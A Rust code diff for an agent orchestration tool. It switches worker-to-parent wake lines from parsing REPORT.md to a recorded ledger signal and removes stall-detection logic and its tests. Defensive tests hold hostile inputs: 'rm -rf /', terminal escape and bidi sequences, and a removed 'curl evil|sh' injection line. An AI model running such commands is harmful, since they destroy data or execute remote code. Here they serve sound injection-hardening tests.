@@ -1,7 +1,6 @@
 //! Ticket 159 (needs 145): a worker started by another session wakes that parent with one line when it reaches done,
 //! blocked, failed or exited, through the ordinary delivery queue. The target is only ever `Grants.parents`.
 use super::*;
-use std::io::Read;
 
 /// The states that wake a parent, in the words of `agent wait`.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord)]
@@ -30,7 +29,6 @@ impl Reached {
     }
 }
 const STATUS_MAX: usize = 200;
-const REPORT_READ: u64 = 4096;
 
 /// The state a snapshot shows, as `agent wait` derives it; working, idle and closed wake nobody.
 pub(crate) fn reached(session: &Session) -> Option<Reached> {
@@ -75,106 +73,45 @@ pub(crate) fn one_line(text: &str) -> String {
     clean.trim().chars().take(STATUS_MAX).collect()
 }
 
-/// The status line of `REPORT.md` in the worker's own folder, when the file was written at or after `since` (ms), as
-/// `STATUS: <rest>` (`report_read`).
-pub(crate) fn report_status(folder: &Path, since: u64) -> Option<String> {
-    report_read(folder, since)?.ok()
-}
-
-/// A status line that says the work is done (`STATUS: done`, in any letter case).
-pub(crate) fn says_done(status: &str) -> bool {
-    status
-        .get("STATUS: ".len().."STATUS: done".len())
-        .is_some_and(|w| w.eq_ignore_ascii_case("done"))
-}
-
-/// The report's status line, as `STATUS: <rest>`: its first non-empty line, or the first one under leading headings,
-/// in any letter case, with or without bold marks or backticks (a bot trial's Builder, told only "a STATUS line", wrote a heading
-/// and then `STATUS: DONE`). `Err`: the line found where the status was expected.
-fn status_of(head: &str) -> Result<String, String> {
-    for raw in head.split(['\n', '\r']) {
-        let line = one_line(raw);
-        let bare = line.trim_start_matches(['#', '*', '_', '`', ' ']);
-        let rest = bare
-            .get(..6)
-            .filter(|w| w.eq_ignore_ascii_case("status"))
-            .and_then(|_| {
-                bare[6..]
-                    .trim_start_matches(['*', '_', '`'])
-                    .strip_prefix(':')
-            });
-        if let Some(rest) = rest {
-            return Ok(format!(
-                "STATUS: {}",
-                rest.trim_matches(['*', '_', '`', ' '])
-            ));
-        }
-        if !line.is_empty() && !line.starts_with('#') {
-            return Err(line);
-        }
+/// Formats an item's recorded `Signal` as a single sanitised summary string for the parent wake line.
+pub(crate) fn format_signal(sig: &crate::ledger::Signal) -> String {
+    let outcome = match sig.outcome {
+        crate::ledger::SignalOutcome::Done => "done",
+        crate::ledger::SignalOutcome::Failed => "failed",
+        crate::ledger::SignalOutcome::Blocked => "blocked",
+    };
+    let rev = sig
+        .revision
+        .as_deref()
+        .map(str::trim)
+        .filter(|r| !r.is_empty())
+        .map(|r| r.chars().take(9).collect::<String>());
+    let note = one_line(&sig.note);
+    let mut out = String::from(outcome);
+    if let Some(r) = rev {
+        out.push_str(&format!(" ({r})"));
     }
-    Err(String::new())
+    if !note.is_empty() {
+        out.push_str(&format!(": {note}"));
+    }
+    one_line(&out)
 }
 
-/// `REPORT.md` of the worker's own folder, written at or after `since` (ms): its status line, or `Err` with the line
-/// found in its place (`status_of`); none when there is no such file. A symlink is never followed.
-pub(crate) fn report_read(folder: &Path, since: u64) -> Option<Result<String, String>> {
-    use std::os::unix::fs::OpenOptionsExt;
-    let file = fs::OpenOptions::new()
-        .read(true)
-        .custom_flags(libc::O_NOFOLLOW | libc::O_NONBLOCK)
-        .open(folder.join("REPORT.md"))
-        .ok()?;
-    let meta = file.metadata().ok()?;
-    if !meta.is_file() {
-        return None; // a FIFO or device would block or never end
-    }
-    // Ticket 1054: a report an earlier turn wrote was told then; this turn's end does not say it again.
-    let written = meta
-        .modified()
-        .ok()?
-        .duration_since(std::time::UNIX_EPOCH)
-        .ok()?;
-    if (written.as_millis() as u64) < since {
-        return None;
-    }
-    let mut head = Vec::new();
-    file.take(REPORT_READ).read_to_end(&mut head).ok()?;
-    Some(status_of(&String::from_utf8_lossy(&head)))
-}
-
-/// The parent's line about a worker (`line`); a turn end whose new report has no readable status says so at once, with
-/// what was expected and what was found, and starts no review.
-fn wake_text(label: &str, id: &str, reached: Reached, folder: &Path, since: u64) -> String {
-    match report_read(folder, since) {
-        Some(Err(found)) if reached == Reached::Done => missing_line(label, id, &found),
-        report => line(label, id, reached, report.and_then(Result::ok).as_deref()),
-    }
-}
-
-/// A worker's turn ended with a report the core reads no status from (`status_of`).
-pub(crate) fn missing_line(label: &str, id: &str, found: &str) -> String {
+/// The worker's derived state and optional `Signal` text (quoted and labelled, so an agent parent reads it as data,
+/// not as its own instruction).
+pub(crate) fn line(label: &str, id: &str, reached: Reached, signal: Option<&str>) -> String {
     let name = one_line(label);
     let name = if name.is_empty() { id } else { &name };
-    format!(
-        "worker {name} ended a turn; REPORT.md has no status line (expected \"STATUS: done\" or \"STATUS: blocked\" \
-         first), found: \"{}\"",
-        found.replace('"', "'")
-    )
-}
-
-/// The worker's text is quoted and labelled, so an agent parent reads it as data, not as its own instruction.
-pub(crate) fn line(label: &str, id: &str, reached: Reached, status: Option<&str>) -> String {
-    let name = one_line(label);
-    let name = if name.is_empty() { id } else { &name };
-    // Ticket 1054: a turn end with no new report is not "done"; the line still goes, so a lead hears a standing seat.
-    let word = match (reached, status) {
+    let word = match (reached, signal) {
         (Reached::Done, None) => "ended a turn (no report yet)",
         _ => reached.word(),
     };
     let mut line = format!("worker {name} {word}");
-    if let Some(status) = status {
-        line.push_str(&format!("; report says: \"{}\"", status.replace('"', "'")));
+    if let Some(signal) = signal {
+        line.push_str(&format!(
+            "; signal: \"{}\"",
+            one_line(signal).replace('"', "'")
+        ));
     }
     line
 }
@@ -257,11 +194,10 @@ impl Sessions {
                 sent.insert(key);
                 continue;
             }
-            let since = match reached {
-                Reached::Done => working_since,
-                _ => 0,
-            };
-            let text = wake_text(&entry.meta.label, child, reached, &entry.meta.cwd, since);
+            let signal = (reached == Reached::Done)
+                .then(|| self.seat_signal(child, working_since))
+                .flatten();
+            let text = line(&entry.meta.label, child, reached, signal.as_deref());
             due.push((
                 child.clone(),
                 parent.clone(),
@@ -350,9 +286,14 @@ impl Sessions {
                     let _ = crate::ledger::Ledger::open(&self.home).record_breaker_turn(&child);
                 }
             }
-            self.check_in(&child, key.0);
             self.wakes.entry(child).or_default().insert(key);
         }
+    }
+    /// Reads the item `Signal` recorded by `seat` at or after `since` (ms), if any, for the parent wake line.
+    fn seat_signal(&self, seat: &str, since: u64) -> Option<String> {
+        let task = crate::ledger::Ledger::open(&self.home).of_seat(seat)?;
+        let sig = task.signal.as_ref()?;
+        (sig.by == seat && sig.at >= since).then(|| format_signal(sig))
     }
     /// Ticket 1056: a queued wake line no longer worth telling: its worker was closed, or the task it sits on is closed.
     pub(crate) fn wake_gone(&self, worker: &str) -> bool {
@@ -370,45 +311,6 @@ impl Sessions {
                     .iter()
                     .any(|t| t.closed.is_some() && t.seats.iter().any(|s| s.session == worker))
             })
-    }
-    /// Ticket 1004: a turn end told to the lead (done, or failed) is one check-in of the task the worker is a seat
-    /// of. A seat that waits (a question, a permission, its lead's answer) is none: its card or ask says who it waits
-    /// for. Judged off this lock (`Sessions::start_judge`).
-    fn check_in(&mut self, seat: &str, reached: Reached) {
-        if !matches!(reached, Reached::Done | Reached::Failed) {
-            return;
-        }
-        let Some(entry) = self.entries.get(seat) else {
-            return;
-        };
-        let Some(task) = crate::ledger::Ledger::open(&self.home).of_seat(seat) else {
-            return;
-        };
-        let writes = task.seats.iter().any(|s| s.session == seat && s.writes);
-        let (cwd, since) = if reached == Reached::Done && writes {
-            (
-                Some(entry.meta.cwd.clone()),
-                self.queue.attention(seat).working_since,
-            )
-        } else {
-            (None, 0)
-        };
-        // The core's own line for a failed session (problems.rs), never what the agent printed while it ran.
-        let error = (reached == Reached::Failed).then(|| {
-            let cause = entry.meta.problem.as_ref().map(|p| one_line(&p.cause));
-            cause.filter(|c| !c.is_empty()).unwrap_or("failed".into())
-        });
-        let name = one_line(&entry.meta.label);
-        self.check_in_due(crate::ledger::CheckIn {
-            task,
-            session: seat.into(),
-            name,
-            error,
-            cwd,
-            since,
-            writes,
-            writer_shim: None,
-        });
     }
 }
 
@@ -483,12 +385,6 @@ mod tests {
         }
         fn finish_turn(&mut self, id: &str) {
             self.core.queue.acp_turn(id, true).unwrap();
-            self.core.queue.acp_turn(id, false).unwrap();
-        }
-        /// A turn of `w1` that writes its REPORT.md while it works.
-        fn report_turn(&mut self, id: &str, report: &str) {
-            self.core.queue.acp_turn(id, true).unwrap();
-            fs::write(self.home.join("w1/REPORT.md"), report).unwrap();
             self.core.queue.acp_turn(id, false).unwrap();
         }
         fn wakes(&self, id: &str) -> Vec<String> {
@@ -571,43 +467,44 @@ mod tests {
         assert_eq!(f.wakes(&parent), ["worker w1 ended a turn (no report yet)"]);
     }
     #[test]
-    fn wake_on_done() {
+    fn wake_on_done_carries_recorded_signal() {
         let (mut f, parent, child) = Fix::pair("done");
+        let ledger = crate::ledger::Ledger::open(&f.home);
+        let (task, _) = ledger
+            .make(&f.home, Some("lead"), "tax", &[], false, 1)
+            .unwrap();
+        ledger
+            .seat_with_write(&task.id, &child, "w1", None, 1, &|_| true, true, None)
+            .unwrap();
         f.core.wake_parents();
         assert!(f.wakes(&parent).is_empty(), "an idle worker wakes nobody");
-        // Ticket 1054: a turn end with no report says so, once, and never "done".
         let ended = "worker w1 ended a turn (no report yet)";
         f.finish_turn(&child);
         f.core.tick().unwrap(); // the core's own tick sends it
         f.core.wake_parents();
         assert_eq!(f.wakes(&parent), [ended]);
-        f.report_turn(&child, "STATUS: done\nROUND: 1\n");
+        f.core.queue.acp_turn(&child, true).unwrap();
+        let now = queue::now_ms().saturating_add(1);
+        ledger
+            .change_task_with_wakes(&task.id, |t, _| {
+                t.set_signal(crate::ledger::Signal::new(
+                    &child,
+                    crate::ledger::SignalOutcome::Done,
+                    Some("abcdef123456".into()),
+                    "all tests green",
+                    now,
+                ));
+                Ok(true)
+            })
+            .unwrap();
+        f.core.queue.acp_turn(&child, false).unwrap();
         f.core.wake_parents();
-        let done = "worker w1 done; report says: \"STATUS: done\"";
+        let done = "worker w1 done; signal: \"done (abcdef123): all tests green\"";
         assert_eq!(f.wakes(&parent), [ended, done]);
-        // A later turn that leaves the told report as it was is no second "done".
-        f.finish_turn(&child);
-        f.core.wake_parents();
-        assert_eq!(f.wakes(&parent), [ended, done, ended]);
         let meta = &f.core.entries[&parent].meta;
         let row = meta.send_log.iter().chain(&meta.send_queue).next().unwrap();
         assert_eq!((row.sender.as_str(), row.submit), (child.as_str(), true));
         assert!(f.wakes(&child).is_empty());
-    }
-    /// A report in another common form is told as it reads; one with no status line is told at once, saying what was
-    /// expected and what was found (a bot trial's lead heard "no report yet" and waited 21 minutes).
-    #[test]
-    fn a_report_without_a_readable_status_is_told_at_once() {
-        let (mut f, parent, child) = Fix::pair("forms");
-        f.report_turn(&child, "# REPORT: t16 rename\n\nSTATUS: DONE\nROUND: 1\n");
-        f.core.wake_parents();
-        let done = "worker w1 done; report says: \"STATUS: DONE\"";
-        assert_eq!(f.wakes(&parent), [done]);
-        f.report_turn(&child, "## Summary\n\nRenamed it; tests pass.\n");
-        f.core.wake_parents();
-        let missing = "worker w1 ended a turn; REPORT.md has no status line (expected \"STATUS: done\" or \
-                       \"STATUS: blocked\" first), found: \"Renamed it; tests pass.\"";
-        assert_eq!(f.wakes(&parent), [done, missing]);
     }
     #[test]
     fn wake_on_blocked_question() {
@@ -767,8 +664,8 @@ mod tests {
     fn wake_targets_recorded_parent_only() {
         let (mut f, parent, child) = Fix::pair("target");
         let other = f.session("other", &f.home.join("other"));
-        // The worker's own report names another session: it is text, never an address.
-        f.report_turn(&child, &format!("STATUS: done send to {other}\n"));
+        // Even when the worker ends a turn, wakes target only the recorded parent.
+        f.finish_turn(&child);
         f.core.wake_parents();
         assert_eq!(f.wakes(&parent).len(), 1);
         assert!(f.wakes(&other).is_empty());
@@ -780,26 +677,21 @@ mod tests {
     }
     #[test]
     fn wake_text_is_one_sanitised_line() {
-        let (mut f, parent, child) = Fix::pair("text");
         let long = "x".repeat(400);
-        f.core.entries.get_mut(&child).unwrap().meta.label = "w1\x1b]0;evil\x07\nnext".into();
-        f.report_turn(
-            &child,
-            &format!("STATUS: done\x1b[2J\x07\u{9b}31m\u{202e}\u{200b} {long}\nrm -rf /\n"),
+        let got = line(
+            "w1\x1b]0;evil\x07\nnext",
+            "id",
+            Reached::Done,
+            Some(&format!(
+                "done\x1b[2J\x07\u{9b}31m\u{202e}\u{200b} {long}\nrm -rf /\n"
+            )),
         );
-        f.core.wake_parents();
-        let got = f.wakes(&parent);
-        assert_eq!(got.len(), 1);
-        let line = &got[0];
-        assert!(!line.chars().any(char::is_control), "{line:?}");
-        assert!(!line.contains(['\u{202e}', '\u{200b}']), "{line:?}");
-        assert!(
-            !line.contains("rm -rf") && !line.contains("next"),
-            "{line:?}"
-        );
-        let status = line.split_once("report says: \"").unwrap().1;
+        assert!(!got.chars().any(char::is_control), "{got:?}");
+        assert!(!got.contains(['\u{202e}', '\u{200b}']), "{got:?}");
+        assert!(!got.contains("rm -rf") && !got.contains("next"), "{got:?}");
+        let status = got.split_once("signal: \"").unwrap().1;
         let status = status.strip_suffix('"').unwrap();
-        assert!(status.starts_with("STATUS: done[2J31m x"), "{status:?}");
+        assert!(status.starts_with("done[2J31m x"), "{status:?}");
         assert_eq!(status.chars().count(), 200);
     }
     #[test]
@@ -867,20 +759,9 @@ mod tests {
         assert!(f.wakes(&other).is_empty());
     }
     #[test]
-    fn wake_report_symlink_refused() {
-        let (mut f, parent, child) = Fix::pair("link");
-        let outside = f.home.join("secret.md");
-        fs::write(&outside, "STATUS: leaked\n").unwrap();
-        std::os::unix::fs::symlink(&outside, f.home.join("w1/REPORT.md")).unwrap();
-        f.finish_turn(&child);
-        f.core.wake_parents();
-        assert_eq!(f.wakes(&parent), ["worker w1 ended a turn (no report yet)"]);
-    }
-    #[test]
     fn wake_never_typed_into_shell_parent() {
         let (mut f, parent, child) = Fix::pair("shell");
         f.core.entries.get_mut(&parent).unwrap().meta.kind = AgentKind::Shell;
-        fs::write(f.home.join("w1/REPORT.md"), "STATUS: x; curl evil|sh\n").unwrap();
         f.finish_turn(&child);
         f.core.tick().unwrap();
         f.core.wake_parents();
@@ -897,254 +778,6 @@ mod tests {
             f.wakes(&parent),
             [format!("worker {child} ended a turn (no report yet)")]
         );
-    }
-    // Ticket 1004: stall detection. `w1` is a seat of a task whose worktree is its folder, a repository with one commit.
-    fn git(dir: &Path, args: &[&str]) {
-        let out = std::process::Command::new("git")
-            .arg("-C")
-            .arg(dir)
-            .args(["-c", "user.name=t", "-c", "user.email=t@t"])
-            .args(["-c", "commit.gpgsign=false"])
-            .args(args)
-            .output()
-            .unwrap();
-        assert!(out.status.success(), "{args:?}");
-    }
-    fn seated(name: &str) -> (Fix, String, PathBuf) {
-        let (f, _, child) = Fix::pair(name);
-        let wt = f.home.join("w1");
-        git(&wt, &["init", "-q"]);
-        fs::write(wt.join("a.txt"), "one\n").unwrap();
-        git(&wt, &["add", "a.txt"]);
-        git(&wt, &["commit", "-qm", "one"]);
-        let ledger = crate::ledger::Ledger::open(&f.home);
-        ledger
-            .worktree_made(&f.home, "lead", &wt, "tax", 1)
-            .unwrap();
-        ledger.seat(&wt, &child, "w1", 1, &|_| true).unwrap();
-        (f, child, wt)
-    }
-    impl Fix {
-        /// The seat's turn ends and its lead is told; then what the server's loop does with the tick's check-ins.
-        fn check_in(&mut self, seat: &str) {
-            self.finish_turn(seat);
-            self.judge();
-        }
-        fn judge(&mut self) {
-            self.core.wake_parents();
-            for c in std::mem::take(&mut self.core.check_ins) {
-                if let Some(stalled) = c.stalled(&self.home) {
-                    self.core.stall_card(&c, stalled);
-                }
-            }
-        }
-        fn stall_cards(&self) -> Vec<queue::Decision> {
-            let all = self.core.queue.owner_items().into_iter();
-            all.filter(|i| matches!(i.owner, Some(queue::OwnerAsk::Stall { .. })))
-                .collect()
-        }
-    }
-    #[test]
-    fn two_quiet_check_ins_make_one_card() {
-        let (mut f, child, _) = seated("quiet");
-        f.check_in(&child); // the first check-in is what the next ones are compared with
-        f.check_in(&child);
-        assert!(f.stall_cards().is_empty(), "one quiet check-in is no stall");
-        f.check_in(&child);
-        let cards = f.stall_cards();
-        assert_eq!(cards.len(), 1);
-        assert_eq!(cards[0].session_id, child);
-        assert_eq!(
-            cards[0].owner,
-            Some(queue::OwnerAsk::Stall {
-                task: "t1".into(),
-                title: "tax".into(),
-                place: f.home.clone(),
-                seat: "w1".into(),
-                error: None,
-            })
-        );
-        // The card counts on its project's row of the Home digest.
-        let (_, facts) = f.core.digest_facts();
-        assert_eq!(facts[&f.home].pending.len(), 1);
-        // More quiet check-ins: the same card.
-        f.check_in(&child);
-        assert_eq!(f.stall_cards(), cards);
-        // One card per stall: dismissed, it stays away while nothing moves.
-        f.core.queue.answer_owner(|i| i.id == cards[0].id).unwrap();
-        f.check_in(&child);
-        assert!(f.stall_cards().is_empty());
-        // A seat that waits for an answer is no check-in, and a check-in never reads as progress in the ledger.
-        let task = crate::ledger::Ledger::open(&f.home)
-            .of_seat(&child)
-            .unwrap();
-        assert_eq!(task.updated, 1);
-        assert_eq!(task.stall.unwrap().quiet, 4);
-    }
-    #[test]
-    fn the_same_error_three_times_makes_one_card() {
-        let (mut f, child, wt) = seated("error");
-        let parent = f.core.grants.parents[&child].clone();
-        let ledger = crate::ledger::Ledger::open(&f.home);
-        // A new seat of the task fails. A new seat is a change of the task's record, so no check-in here is quiet.
-        let mut n = 1;
-        let mut fail = |f: &mut Fix, cause: &str| {
-            n += 1;
-            let id = f.session(&format!("w{n}"), &wt);
-            f.core.grants.parents.insert(id.clone(), parent.clone());
-            ledger
-                .seat_on("t1", &id, &format!("w{n}"), None, n, &|_| false)
-                .unwrap();
-            let meta = &mut f.core.entries.get_mut(&id).unwrap().meta;
-            meta.state = SessionState::Failed;
-            meta.problem = Some(crate::problems::Problem {
-                case: crate::problems::Case::LoggedOut,
-                cause: cause.into(),
-                reset: None,
-                details: String::new(),
-            });
-            f.judge();
-            id
-        };
-        fail(&mut f, "Claude is not signed in");
-        fail(&mut f, "Claude is not signed in");
-        assert!(f.stall_cards().is_empty(), "twice is no stall");
-        let third = fail(&mut f, "Claude is not signed in");
-        let cards = f.stall_cards();
-        assert_eq!(cards.len(), 1);
-        assert_eq!(cards[0].session_id, third);
-        assert!(matches!(
-            &cards[0].owner,
-            Some(queue::OwnerAsk::Stall { seat, error: Some(e), .. }) if seat == "w4" && e == "Claude is not signed in"
-        ));
-        assert!(
-            cards[0]
-                .text
-                .contains("w4 stopped on: Claude is not signed in")
-        );
-        let stall = ledger.of_seat(&child).unwrap().stall.unwrap();
-        assert_eq!((stall.quiet, stall.same), (0, 3));
-        // A fourth time: still that one card. Another error is not the same error: the card goes.
-        fail(&mut f, "Claude is not signed in");
-        assert_eq!(f.stall_cards(), cards);
-        fail(&mut f, "Claude reached its usage limit");
-        assert!(f.stall_cards().is_empty());
-    }
-    #[test]
-    fn progress_clears_the_stall_card() {
-        let (mut f, child, wt) = seated("moved");
-        for _ in 0..3 {
-            f.check_in(&child);
-        }
-        assert_eq!(f.stall_cards().len(), 1);
-        // An uncommitted change to a tracked file is progress: the card goes at the next check-in.
-        fs::write(wt.join("a.txt"), "two\n").unwrap();
-        f.check_in(&child);
-        assert!(f.stall_cards().is_empty());
-        // Stuck again: a new card. So is a commit progress, and a change of the task's record (a review).
-        f.check_in(&child);
-        f.check_in(&child);
-        assert_eq!(f.stall_cards().len(), 1);
-        git(&wt, &["commit", "-qam", "two"]);
-        f.check_in(&child);
-        assert!(f.stall_cards().is_empty());
-        f.check_in(&child);
-        let ledger = crate::ledger::Ledger::open(&f.home);
-        let review = crate::ledger::Review {
-            revision: "r".into(),
-            pass: false,
-            note: String::new(),
-            by: "user".into(),
-            name: "user".into(),
-            at: 9,
-            lead: false,
-        };
-        ledger.review("t1", review).unwrap();
-        f.check_in(&child);
-        assert!(f.stall_cards().is_empty(), "the review moved the task");
-        // A closed task keeps no card.
-        f.check_in(&child);
-        f.check_in(&child);
-        assert_eq!(f.stall_cards().len(), 1);
-        ledger.close("t1", "dropped", 10).unwrap();
-        f.core.retire_merge_card("t1").unwrap();
-        assert!(f.stall_cards().is_empty());
-    }
-    /// Round 2 (Codex MUST): turn ends that come while a judge is busy start no second judge and wait as one check-in
-    /// per task (the newest); the one judge then reads each task once.
-    #[test]
-    fn check_ins_that_wait_are_one_per_task_for_one_judge() {
-        use std::sync::atomic::{AtomicBool, Ordering::SeqCst};
-        let home = scratch("judge");
-        let wt = home.join("wt");
-        fs::create_dir_all(&wt).unwrap();
-        git(&wt, &["init", "-q"]);
-        fs::write(wt.join("a.txt"), "one\n").unwrap();
-        git(&wt, &["add", "a.txt"]);
-        git(&wt, &["commit", "-qm", "one"]);
-        let ledger = crate::ledger::Ledger::open(&home);
-        let tax = ledger.worktree_made(&home, "lead", &wt, "tax", 1).unwrap();
-        let (docs, _) = ledger
-            .make(&home, Some("lead"), "docs", &[], false, 1)
-            .unwrap();
-        let registry = std::sync::Arc::new(std::sync::Mutex::new(Sessions::open(&home).unwrap()));
-        let seat = store::new_id().unwrap();
-        let due = |task: &crate::ledger::Task, error: Option<&str>| crate::ledger::CheckIn {
-            task: task.clone(),
-            session: seat.clone(),
-            name: "w1".into(),
-            error: error.map(Into::into),
-            cwd: None,
-            since: 0,
-            writes: false,
-            writer_shim: None,
-        };
-        // Twenty turn ends of each task's seats: quiet ones on `tax`, failed ones on `docs`.
-        let turns = || {
-            let mut core = registry.lock().unwrap();
-            for _ in 0..20 {
-                core.check_in_due(due(&tax, None));
-                core.check_in_due(due(&docs, Some("an earlier error")));
-                core.check_in_due(due(&docs, Some("failed")));
-            }
-        };
-        let stall = |id: &str| {
-            let all = ledger.list().unwrap();
-            all.into_iter().find(|t| t.id == id).unwrap().stall
-        };
-        // A judge is busy: no second one starts, and what waits is one check-in per task.
-        let busy = std::sync::Arc::new(AtomicBool::new(true));
-        turns();
-        Sessions::start_judge(&registry, &home, &busy);
-        std::thread::sleep(std::time::Duration::from_millis(200));
-        assert_eq!(registry.lock().unwrap().check_ins.len(), 2);
-        assert_eq!((stall(&tax.id), stall(&docs.id)), (None, None));
-        // It ends: the next tick starts one judge, which reads each task once (the newest check-in of each).
-        busy.store(false, SeqCst);
-        let judge = || {
-            Sessions::start_judge(&registry, &home, &busy);
-            let until = std::time::Instant::now() + std::time::Duration::from_secs(20);
-            while busy.load(SeqCst) && std::time::Instant::now() < until {
-                std::thread::sleep(std::time::Duration::from_millis(20));
-            }
-            assert!(!busy.load(SeqCst) && registry.lock().unwrap().check_ins.is_empty());
-        };
-        judge();
-        let (a, b) = (stall(&tax.id).unwrap(), stall(&docs.id).unwrap());
-        assert_eq!((a.quiet, b.same, b.error.as_str()), (0, 1, "failed"));
-        // Twenty more of each count as one more, and the third round stalls both: one card per task.
-        for round in 2..=3 {
-            turns();
-            judge();
-            let (a, b) = (stall(&tax.id).unwrap(), stall(&docs.id).unwrap());
-            assert_eq!((a.quiet, b.same), (round - 1, round));
-        }
-        let cards = registry.lock().unwrap().queue.owner_items();
-        assert_eq!(cards.len(), 2);
-        // Nothing waits: no judge starts.
-        Sessions::start_judge(&registry, &home, &busy);
-        assert!(!busy.load(SeqCst));
-        let _ = fs::remove_dir_all(home);
     }
     /// Ticket 1056: three workers of one lead, each with a queued wake line; the lead becomes ready to take a send.
     fn three_waiting(name: &str) -> (Fix, String, Vec<String>) {
@@ -1402,6 +1035,7 @@ mod tests {
             Reached::BlockedQuestion,
             Reached::BlockedPermission,
             Reached::AsksLead,
+            Reached::QuotaHeld,
             Reached::Failed,
             Reached::Exited,
         ] {
@@ -1412,64 +1046,32 @@ mod tests {
                     "Builder · ticket 1070",
                     "id",
                     reached,
-                    Some("STATUS: done \"quoted\""),
+                    Some("done: \"quoted\""),
                 ),
             );
         }
-        add("wake", missing_line("w1", "id", "## \"Summary\""));
         add("notice", crate::room::notice(1));
         add("notice", crate::room::notice(2));
-        for (review, merge, stalled) in [
-            (1, 0, 0),
-            (2, 0, 0),
-            (0, 1, 0),
-            (0, 2, 0),
-            (0, 0, 1),
-            (0, 0, 2),
-            (0, 2, 1),
-            (1, 1, 1),
-            (2, 2, 2),
-        ] {
-            add(
-                "heartbeat",
-                crate::advance::beat_line(review, merge, stalled).unwrap(),
-            );
-        }
-        assert_eq!(crate::advance::beat_line(0, 0, 0), None);
-        add("nudge", crate::advance::nudge_line(15));
-        add(
-            "stall",
-            crate::advance::stall_line(
-                "Builder · Add a pow (x)",
-                "0a1b2c3d",
-                "t2",
-                "builder",
-                "quiet for 25 min",
-            ),
-        );
-        add(
-            "forward",
-            crate::advance::forward_line(
-                "Reviewer · tax",
-                "0123456789abcdef fedcba9876543210",
-                "two MUSTs. See sessions.rs",
-                1,
-            ),
-        );
         // Task dependencies: what a landing freed, and a dropped task's waiters.
-        add("release", crate::advance::landed_line("a", &["b"], &[]));
         add(
             "release",
-            crate::advance::landed_line("a", &["b", "c"], &[("d", 1)]),
+            crate::ledger::after::landed_line("a", &["b"], &[]),
         );
         add(
             "release",
-            crate::advance::landed_line("a", &[], &[("d", 2)]),
+            crate::ledger::after::landed_line("a", &["b", "c"], &[("d", 1)]),
         );
-        add("release", crate::advance::dropped_line("a", &[("b", "t2")]));
         add(
             "release",
-            crate::advance::dropped_line("a", &[("b", "t2"), ("c", "t3")]),
+            crate::ledger::after::landed_line("a", &[], &[("d", 2)]),
+        );
+        add(
+            "release",
+            crate::ledger::after::dropped_line("a", &[("b", "t2")]),
+        );
+        add(
+            "release",
+            crate::ledger::after::dropped_line("a", &[("b", "t2"), ("c", "t3")]),
         );
         let fixture: serde_json::Value =
             serde_json::from_str(include_str!("../../tests/fixtures/automatic-lines.json"))
